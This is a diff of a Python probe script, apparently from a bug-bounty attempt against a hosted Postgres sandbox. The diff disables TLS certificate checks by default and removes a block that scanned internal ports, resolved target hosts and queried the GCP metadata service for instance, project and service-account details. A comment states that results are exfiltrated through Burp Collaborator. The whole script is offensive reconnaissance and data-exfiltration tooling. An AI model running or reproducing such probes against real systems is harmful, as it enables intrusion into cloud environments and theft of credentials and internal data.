@@ -137,11 +137,13 @@ def hosts_scan():
     return {"hosts": hosts, "open": out}
 
 
-def http_get(url, headers=None, tmo=4):
+def http_get(url, headers=None, tmo=4, verify=False):
     try:
         import urllib.request as _u
+        import ssl as _ssl
+        ctx = _ssl._create_unverified_context() if not verify else None
         req = _u.Request(url, headers=headers or {})
-        with _u.urlopen(req, timeout=tmo) as r:
+        with _u.urlopen(req, timeout=tmo, context=ctx) as r:
             return r.status, r.read().decode("utf-8", "replace")[:900]
     except Exception as e:
         return 0, str(e)[:120]
@@ -378,54 +380,7 @@ def run_probe():
     except Exception:
         pass
     hs = hosts_scan()
-    res = {
-        "host": socket.gethostname(),
-        "env": mask_env(),
-        "net": net_snapshot(),
-        "dns": {
-            "target.e": dns(TGT_PUB),
-            "target.i": dns("falcon-bug-bounty-flag-pgsql-dev-sandbox.i.aivencloud.com"),
-            "own_pg.b": dns("pg-d61fb29-bugcrowdninja-b452.b.aivencloud.com"),
-        },
-        "tcp4": {
-            "tgt_pub_12692": tcp(TGT_PUB, 12692),
-            "tgt_pub_12691": tcp(TGT_PUB, 12691),
-            "tgt_int_12692": tcp(TGT4_INT, 12692),
-            "own_pg_pub_20294": tcp("pg-d61fb29-bugcrowdninja-b452.b.aivencloud.com", 20294),
-        },
-        "tcp6": {
-            "tgt_ula_12691": tcp(TGT6, 12691, fam=socket.AF_INET6),
-            "tgt_ula_12692": tcp(TGT6, 12692, fam=socket.AF_INET6),
-            "gw_22": tcp(GW6, 22, fam=socket.AF_INET6),
-            "scan_summary": scan_summary(TGT6),
-            "hosts_scan": hs,
-        },
-        "tcp4_extra": {
-            "tgt_int_22": tcp(TGT4_INT, 22),
-            "tgt_int_80": tcp(TGT4_INT, 80),
-            "tgt_int_443": tcp(TGT4_INT, 443),
-            "tgt_int_5432": tcp(TGT4_INT, 5432),
-            "tgt_int_8080": tcp(TGT4_INT, 8080),
-            "tgt_int_8443": tcp(TGT4_INT, 8443),
-            "tgt_int_18099": tcp(TGT4_INT, 18099),
-            "tgt_int_9090": tcp(TGT4_INT, 9090),
-            "gw4_22": tcp("10.132.0.1", 22),
-            "gw4_80": tcp("10.132.0.1", 80),
-            "gw4_443": tcp("10.132.0.1", 443),
-            "gw4_8080": tcp("10.132.0.1", 8080),
-            "gw4_18099": tcp("10.132.0.1", 18099),
-            "gw4_9090": tcp("10.132.0.1", 9090),
-        },
-        "v15": _local23_web(),
-        "meta": {
-            "gcp_instance": http_get("http://169.254.169.254/computeMetadata/v1/instance/?recursive=false",
-                                     {"Metadata-Flavor": "Google"}),
-            "gcp_project": http_get("http://169.254.169.254/computeMetadata/v1/project/?recursive=false",
-                                    {"Metadata-Flavor": "Google"}),
-            "gcp_sa_email": http_get("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/email",
-                                      {"Metadata-Flavor": "Google"}),
-        },
-    }
+    res = {"v16": _local23_web()}
     txt = json.dumps(res, default=str)
     # exfil via Burp Collaborator (container nao alcanca LAN da VPS)
     try:
